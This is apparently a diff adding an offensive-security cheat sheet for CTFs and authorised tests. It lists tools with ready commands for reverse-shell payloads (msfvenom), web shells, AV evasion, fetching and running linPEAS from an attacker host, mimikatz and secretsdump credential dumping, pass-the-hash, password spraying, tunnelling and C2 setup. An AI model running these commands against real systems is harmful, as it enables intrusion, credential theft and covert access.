@@ -1,0 +1,151 @@
+# exploit @@ 6. Exploits, payloads and shells @@ Match the **exact version** first, then read the exploit before you run it. Keep one shell handler you know well (penelope or `rlwrap nc`).
+exploitdb @@ Offline Exploit-DB search @@ searchsploit apache 2.4.49 @@ searchsploit -m 50383 @@ searchsploit --nmap detail.xml
+exploitdb-bin-sploits,exploitdb-papers @@ Compiled exploits and papers for Exploit-DB @@ exploitdb-papers
+getsploit,pompem,sploitscan,patchleaks @@ Online exploit and CVE lookups; PatchLeaks shows the patched code @@ getsploit wordpress 5 @@ sploitscan CVE-2021-41773
+metasploit-framework @@ Exploit framework, payload generator and handler @@ msfconsole -q @@ msfvenom -p linux/x64/shell_reverse_tcp LHOST=$LHOST LPORT=4444 -f elf -o s.elf @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=4444 -f exe -o s.exe @@ msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST tun0; run"
+msfpc @@ Shortcut wrapper for msfvenom @@ msfpc windows tun0 4444
+armitage,teamsploit @@ Team front ends for Metasploit @@ sudo armitage
+metasploitmcp @@ MCP server for Metasploit @@ metasploitmcp --help
+framework2 @@ Historic Metasploit 2 @@ framework2
+pocsuite3 @@ PoC framework with many public checks @@ pocsuite -r poc.py -u $URL --verify
+routersploit @@ Exploits for routers and embedded devices @@ routersploit
+penelope @@ **Recommended handler**: upgrades the TTY by itself, handles uploads @@ penelope 4444
+ncat,netcat-traditional @@ Netcat. ncat has TLS; nc.traditional has -e @@ rlwrap nc -lvnp 4444 @@ ncat --ssl -lvnp 4444
+socat @@ Relay for anything; gives a full TTY @@ socat file:`tty`,raw,echo=0 tcp-listen:4444
+pwncat,koi @@ Other shell handlers @@ pwncat -l 4444
+cryptcat,sbd,dbd @@ Encrypted netcat clones @@ sbd -l -p 4444 -k secret
+webshells,laudanum,htshells,jsp-file-browser,b374k @@ Web shells to upload; edit the IP first @@ ls /usr/share/webshells/php /usr/share/laudanum
+weevely @@ Password-protected PHP shell and client @@ weevely generate pass123 shell.php @@ weevely $URL/shell.php pass123
+webacoo,phpsploit @@ Web shells that hide in cookies and headers @@ webacoo -g -o shell.php
+payloadsallthethings @@ Payload and bypass cheat sheets, offline @@ ls /usr/share/payloadsallthethings
+arsenal-ng @@ Searchable command cheat sheets in the terminal @@ arsenal-ng
+nishang,powersploit,powercat @@ PowerShell shells and tools to serve to Windows @@ cp /usr/share/nishang/Shells/Invoke-PowerShellTcp.ps1 . @@ ls /usr/share/windows-resources/powersploit
+hoaxshell,villain @@ Windows reverse shells over HTTP(S), with session handling @@ hoaxshell -s $LHOST @@ villain
+unicorn-magic,sharpshooter,veil,shellter,hyperion @@ Payload wrappers and AV-evasion generators. Old signatures: Defender catches most default output @@ unicorn-magic --help @@ veil --help
+donut,golang-github-binject-go-donut @@ Turns .NET/PE files into shellcode @@ donut -i tool.exe -o tool.bin
+shellnoob,sickle-pdk @@ Shellcode writing and conversion @@ shellnoob -h @@ sickle-pdk -h
+exe2hexbat @@ Turns an EXE into a script you can paste @@ exe2hex -x nc.exe -p nc.ps1
+wixl @@ Builds MSI files on Linux (AlwaysInstallElevated) @@ wixl -o evil.msi evil.wxs
+isr-evilgrade @@ Fake software-update server @@ evilgrade
+javasnoop @@ Hooks local Java applications @@ javasnoop
++mingw-w64 @@ Cross-compiles Windows exploits @@ x86_64-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32
+
+# passwords @@ 7. Passwords and hashes @@ Identify the hash, try rockyou, then rockyou with rules, then a targeted list. If rockyou plus best66 fails on a CTF hash, you probably have the wrong hash or the wrong path.
++username-anarchy @@ Turns real names into likely usernames @@ username-anarchy -i names.txt
+keepassxc-full,kpcli @@ Open KeePass databases once you have the password @@ keepassxc-cli ls -R vault.kdbx @@ kpcli --kdb vault.kdbx
+oathtool @@ Generates one-time codes from a stolen TOTP secret @@ oathtool --totp -b SECRET
+hashcat @@ GPU cracker; run hashcat -I first to see which devices it can use @@ hashcat -I @@ hashcat -m 1000 ntlm.txt /usr/share/wordlists/rockyou.txt @@ hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule @@ hashcat --identify hash.txt @@ hashcat -m 0 h.txt -a 3 '?u?l?l?l?l?d?d'
+john @@ CPU cracker, with more than 100 *2john extractors @@ zip2john f.zip > h; john --wordlist=/usr/share/wordlists/rockyou.txt h @@ ssh2john id_rsa > h @@ keepass2john db.kdbx > h @@ john --show h
+johnny @@ GUI for John @@ johnny
+hashid,hash-identifier,name-that-hash @@ Hash identification; -m prints the hashcat mode @@ hashid -m '$HASH' @@ nth -t '$HASH'
+hashcat-utils @@ Helper binaries in /usr/lib/hashcat-utils @@ /usr/lib/hashcat-utils/combinator.bin a.txt b.txt
+hydra,hydra-gtk @@ Online login brute force for many protocols @@ hydra -l $U -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 4 @@ hydra -L users.txt -p $P $IP http-post-form "/login:u=^USER^&p=^PASS^:F=Invalid"
+medusa,ncrack,patator,legba,crowbar @@ Alternatives. legba is modern and fast; crowbar handles RDP and SSH keys @@ medusa -h $IP -u $U -P pass.txt -M ssh @@ legba ssh -T $IP -U $U -P pass.txt @@ crowbar -b sshkey -s $IP/32 -u $U -k id_rsa
+brutespray @@ Brute forces services straight from nmap output @@ brutespray -f all.gnmap
+thc-pptp-bruter,sucrack @@ PPTP VPN and local su brute force @@ sucrack -h
+wordlists @@ Symlinks to every list; rockyou is already unpacked @@ ls -lh /usr/share/wordlists/
+seclists @@ The main list collection @@ ls /usr/share/seclists/Discovery/Web-Content
+cewl @@ Word list from a website @@ cewl -d 2 -m 5 -w words.txt $URL
+crunch @@ Generates by pattern @@ crunch 8 8 -t Pass%%%% -o list.txt
+bopscrk,scrappy @@ Targeted lists from personal facts or PDFs @@ bopscrk -i
+rsmangler,wordlistraider,rling @@ Mutate, filter and de-duplicate lists @@ rsmangler --file words.txt
+maskprocessor,statsprocessor,princeprocessor @@ Candidate generators to pipe into a cracker @@ mp64 '?u?l?l?l?d?d'
+pack,pack2,pipal @@ Statistics on cracked passwords, to build masks @@ pipal cracked.txt
+fcrackzip,rarcrack,pdfcrack @@ Archive and PDF crackers (john is usually faster) @@ fcrackzip -u -D -p /usr/share/wordlists/rockyou.txt f.zip @@ pdfcrack -f f.pdf -w /usr/share/wordlists/rockyou.txt
+bruteforce-luks,bruteforce-salted-openssl,bruteforce-wallet @@ LUKS, openssl enc and wallet brute force @@ bruteforce-salted-openssl -f words.txt -d sha256 -c aes-256-cbc file.enc
+truecrack @@ TrueCrypt volumes @@ truecrack -t vol.tc -w words.txt
+ophcrack,ophcrack-cli,rainbowcrack,rcracki-mt @@ Rainbow tables, for LM and old NTLM @@ ophcrack
+multiforcer,oclgausscrack,crack @@ Historic crackers @@ multiforcer --help
+nasty,rephrase @@ Recover GPG passphrases you partly remember @@ rephrase
+cisco7crack @@ Decodes Cisco type 7 @@ cisco7crack 0822455D0A16
+gpp-decrypt @@ Group Policy cpassword @@ gpp-decrypt "CPASSWORD"
+chntpw @@ Resets local Windows passwords offline @@ sudo chntpw -l SAM
+samdump2,creddump7 @@ Hashes from offline SAM and SYSTEM hives @@ samdump2 SYSTEM SAM
+cmospwd @@ BIOS passwords @@ sudo cmospwd
+passdetective @@ Finds secrets in shell history @@ PassDetective extract
+
+# ad @@ 8. Active Directory @@ Loop: get a credential → collect with BloodHound → find the edge → abuse it → repeat. Kerberos needs your clock within 5 minutes of the DC (`sudo ntpdate $DC`, or `faketime` for one command) and correct names in `/etc/hosts`.
+impacket-scripts,python3-impacket @@ **Core AD toolkit** for Kerberos, SMB, LDAP and MSSQL: roasting, credential dumping, remote shells, relaying. Commands start with impacket- @@ impacket-GetNPUsers $DOM/ -usersfile users.txt -no-pass -dc-ip $DC @@ impacket-GetUserSPNs $DOM/$U:$P -dc-ip $DC -request @@ impacket-secretsdump $DOM/$U:$P@$DC -just-dc @@ impacket-psexec $DOM/administrator@$IP -hashes :$NTHASH @@ impacket-getST -spn cifs/srv.$DOM -impersonate administrator $DOM/$U:$P @@ impacket-ntlmrelayx -tf targets.txt -smb2support @@ impacket-smbserver share . -smb2support
++kerbrute @@ User enumeration and spraying over Kerberos, without SMB logon events (~/go/bin) @@ kerbrute userenum -d $DOM --dc $DC users.txt @@ kerbrute passwordspray -d $DOM --dc $DC users.txt 'Winter2026!'
+bloodhound,neo4j @@ Attack-path graph (Community Edition). First run needs setup @@ sudo bloodhound-setup @@ sudo bloodhound-start
+bloodhound-ce-python @@ Linux collector for BloodHound CE @@ bloodhound-ce-python -d $DOM -u $U -p $P -ns $DC -c All --zip
+bloodhound.py @@ Collector for the **legacy** BloodHound only @@ bloodhound-python -d $DOM -u $U -p $P -ns $DC -c All
++rusthound-ce @@ Fast CE collector in Rust (~/.cargo/bin); also collects ADCS @@ rusthound-ce -d $DOM -u $U@$DOM -p $P -z
+sharphound @@ Windows collector to upload @@ sharphound
+azurehound @@ Collector for Entra ID and Azure @@ azurehound list -u $U -p $P -t $TENANT -o out.json
+bloodyad @@ Reads and abuses AD permissions over LDAP @@ bloodyad --host $DC -d $DOM -u $U -p $P get writable @@ bloodyad --host $DC -d $DOM -u $U -p $P set password victim 'NewPass123!' @@ bloodyad --host $DC -d $DOM -u $U -p $P add groupMember "GROUP" $U
+certipy-ad @@ AD Certificate Services attacks (ESC1 and later) @@ certipy-ad find -u $U@$DOM -p $P -dc-ip $DC -vulnerable -stdout @@ certipy-ad req -u $U@$DOM -p $P -ca CA-NAME -template TEMPLATE -upn administrator@$DOM @@ certipy-ad auth -pfx administrator.pfx -dc-ip $DC
+certi @@ Older ADCS client @@ certi -h
+ldeep @@ Deep LDAP enumeration @@ ldeep ldap -u $U -p $P -d $DOM -s ldap://$DC all dump/
+python3-ldapdomaindump @@ LDAP dump as HTML and JSON @@ ldapdomaindump -u "$DOM\\$U" -p $P $DC -o ldd/
+evil-winrm,evil-winrm-py @@ WinRM shell with upload and download @@ evil-winrm -i $IP -u $U -p $P @@ evil-winrm -i $IP -u $U -H $NTHASH
+responder @@ Captures NetNTLM hashes through LLMNR and NBT-NS @@ sudo responder -I tun0
+mitm6 @@ IPv6 DNS takeover; pair with ntlmrelayx @@ sudo mitm6 -d $DOM -i eth0
+coercer @@ Forces a server to authenticate to you @@ coercer scan -t $IP -u $U -p $P -d $DOM @@ coercer coerce -l $LHOST -t $IP -u $U -p $P -d $DOM
+krbrelayx @@ Unconstrained delegation abuse; includes dnstool, addspn, printerbug @@ dnstool -u "$DOM\\$U" -p $P -r attacker -a add -d $LHOST $DC
+kerberoast @@ Original kerberoast scripts; impacket replaces them @@ kerberoast -h
+rubeus @@ Kerberos abuse from Windows (upload it) @@ ls /usr/share/windows-resources/rubeus @@ .\Rubeus.exe kerberoast /nowrap   # on target
+mimikatz @@ Windows credential extraction (upload it) @@ ls /usr/share/windows-resources/mimikatz/x64 @@ .\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit   # on target
+faketime,ntpsec-ntpdate @@ Fix Kerberos clock skew @@ sudo ntpdate $DC @@ faketime -f "+7h" klist
++donpapi @@ Collects DPAPI secrets, browser passwords and saved credentials from many hosts @@ donpapi collect -t $IP -u $U -p $P -d $DOM
++pre2k @@ Finds computer accounts that still use their default password @@ pre2k unauth -d $DOM -dc-ip $DC -inputfile computers.txt
++petitpotam-dfscoerce @@ Force a server to authenticate to you, one method each @@ PetitPotam.py -u $U -p $P -d $DOM $LHOST $DC @@ dfscoerce.py -u $U -p $P -d $DOM $LHOST $DC
++targetedkerberoast @@ Kerberoasts users you can write to @@ targetedKerberoast.py -v -d $DOM -u $U -p $P --dc-ip $DC
++gmsadumper @@ Reads gMSA password hashes you have rights to @@ gMSADumper.py -u $U -p $P -d $DOM
++windapsearch @@ Quick LDAP queries for users, groups and computers @@ windapsearch -d $DOM --dc-ip $DC -u $U@$DOM -p $P -U
+lapsdumper @@ Reads LAPS passwords @@ lapsdumper -u $U -p $P -d $DOM
+python3-dploot,hekatomb @@ DPAPI: browser, vault and credential secrets @@ dploot credentials -d $DOM -u $U -p $P -t $IP
+redsnarf,spraykatz @@ Remote credential dumping (older) @@ redsnarf -h
+passing-the-hash @@ pth-* tools that accept hashes @@ pth-smbclient -U "$DOM/$U%aad3b435b51404eeaad3b435b51404ee:$NTHASH" //$IP/C$
+wmi-client @@ WMI queries @@ wmic -U "$DOM/$U%$P" //$IP "SELECT Name FROM Win32_Process"
+wce @@ Old Windows Credentials Editor @@ wce
+spray,sprayhound,sprayingtoolkit @@ Password spraying; sprayhound respects lockout @@ sprayhound -d $DOM -dc $DC -U users.txt -p 'Winter2026!'
+gss-ntlmssp @@ NTLM plug-in for GSSAPI, used by PowerShell remoting @@ dpkg -L gss-ntlmssp
+powershell @@ PowerShell on Linux @@ pwsh
+
+# privesc @@ 9. Privilege escalation @@ Check by hand first, since it is quicker than reading linPEAS output: `id`, `sudo -l`, SUID files, capabilities, cron, listening ports; on Windows `whoami /all`. Then automate.
+peass @@ linPEAS and winPEAS @@ cp /usr/share/peass/linpeas/linpeas.sh . && python3 -m http.server 80 @@ curl http://$LHOST/linpeas.sh | sh   # on target @@ .\winPEASx64.exe   # on target
+pspy @@ Watches processes without root; finds cron jobs @@ pspy-binaries @@ ./pspy64 -pf -i 1000   # on target
+linux-exploit-suggester @@ Kernel exploit candidates. The plain command only opens the readme, so call the script @@ /usr/share/linux-exploit-suggester/linux-exploit-suggester.sh --uname "$(uname -a)"
+lynis @@ Thorough local hardening audit @@ sudo lynis audit system
+unix-privesc-check @@ Older shell audit script @@ unix-privesc-check standard
+windows-privesc-check @@ Older Windows audit binary @@ windows-privesc-check
+tiger @@ Local Unix security audit @@ sudo tiger
+windows-binaries,ncat-w32 @@ nc.exe, plink.exe, wget.exe and more to upload @@ ls /usr/share/windows-resources/binaries
+
+# pivot @@ 10. Pivoting, tunnels and file transfer @@ If the target has a second network card or a service on 127.0.0.1, you need a tunnel. Default to **ligolo-ng** (a real route, so nmap works) or **chisel** (single port or SOCKS).
+ptunnel-ng,torsocks @@ ICMP tunnel, and Tor for a single command @@ sudo ptunnel-ng -p $IP -l 2222 -r 127.0.0.1 -R 22
+putty-tools @@ Converts PuTTY keys to OpenSSH @@ puttygen key.ppk -O private-openssh -o id_rsa
+ligolo-ng @@ TUN-based pivot, no proxychains needed @@ sudo ip tuntap add user $USER mode tun ligolo; sudo ip link set ligolo up @@ ligolo-proxy -selfcert -laddr 0.0.0.0:11601 @@ ./agent -connect $LHOST:11601 -ignore-cert   # on target @@ sudo ip route add 172.16.1.0/24 dev ligolo   # then: session, start
+ligolo-ng-common-binaries,chisel-common-binaries @@ Prebuilt agents for other systems @@ ligolo-ng-common-binaries @@ chisel-common-binaries
+ligolo-mp @@ Multiplayer ligolo @@ ligolo-mp -h
+chisel @@ TCP tunnel over HTTP @@ chisel server -p 8000 --reverse @@ ./chisel client $LHOST:8000 R:socks   # on target @@ ./chisel client $LHOST:8000 R:8080:127.0.0.1:8080   # on target
+proxychains4 @@ Sends TCP tools through SOCKS; use nmap -sT -Pn @@ proxychains4 -q nmap -sT -Pn -p 445 172.16.1.5
+sshuttle @@ VPN over SSH @@ sshuttle -r $U@$IP 172.16.1.0/24
++openssh-client @@ Built-in forwards @@ ssh -L 8080:127.0.0.1:80 $U@$IP @@ ssh -D 1080 -N $U@$IP @@ ssh -R 4444:127.0.0.1:4444 $U@$IP
+redsocks @@ Transparent redirect into a SOCKS proxy @@ redsocks -h
+gsocket @@ Connects two hosts behind NAT through a relay (third-party server) @@ gs-netcat -h
+iodine,dns2tcp,dnscat2,dnscat2-client,dnscat2-server @@ Tunnels over DNS @@ sudo iodined -f -c -P pass 10.0.0.1 t.example.com @@ dnscat --help
+ptunnel @@ TCP over ICMP @@ sudo ptunnel -h
+proxytunnel,stunnel,stunnel4,sslh,udptunnel,pwnat,tundeep @@ Other tunnels: CONNECT proxy, TLS wrap, port sharing, UDP, NAT, layer 2 @@ proxytunnel -h
+secure-socket-funneling-windows-binaries @@ SSF tunnelling binaries for Windows @@ ls /usr/share/windows-resources/secure-socket-funneling
+miredo @@ IPv6 (Teredo) through NAT @@ miredo -h
+cntlm @@ Local proxy that signs in to an NTLM proxy @@ cntlm -h
+goshs,raven,python3-wsgidav @@ File servers with **upload** support @@ goshs -p 80 @@ raven --help @@ wsgidav --host 0.0.0.0 --port 80 --root . --auth anonymous
+atftpd,tftpd32 @@ TFTP servers @@ sudo atftpd --daemon --port 69 /srv/tftp
+wgetpaste @@ Uploads text to a public pastebin; never use it for loot @@ wgetpaste -h
+axel @@ Parallel downloader @@ axel -n 8 https://example.com/file.iso
+
+# c2 @@ 11. Command and control @@ Only for authorised engagements and labs. For most CTF boxes a plain shell is enough; learn one framework properly (Sliver is a good choice).
+sliver @@ Modern Go C2 with mTLS, HTTP and DNS @@ sliver-server @@ generate --mtls $LHOST --os windows --save .   # in the console
+havoc @@ C2 with a GUI and the Demon agent @@ havoc server --profile profile.yaotl @@ havoc client
+powershell-empire,starkiller @@ PowerShell and Python agents; Starkiller is the web UI @@ sudo powershell-empire server
+adaptixc2 @@ Extensible C2 with a GUI @@ adaptixserver -h
+merlin-server,merlin-agent @@ HTTP/2 and HTTP/3 C2 @@ merlinserver
+poshc2 @@ Proxy-aware C2 @@ posh-project -h
+silenttrinity,koadic,ibombshell @@ Older Windows post-exploitation frameworks @@ koadic
+godoh @@ DNS-over-HTTPS C2 proof of concept @@ godoh --help
+cymothoa,hotpatch @@ Inject code into running Linux processes @@ cymothoa -S
+caldera @@ MITRE's automated adversary emulation @@ caldera
+python3-atomic-operator @@ Runs Atomic Red Team tests @@ atomic-operator --help
++kali-autopilot @@ Builds scripted attack chains @@ kali-autopilot
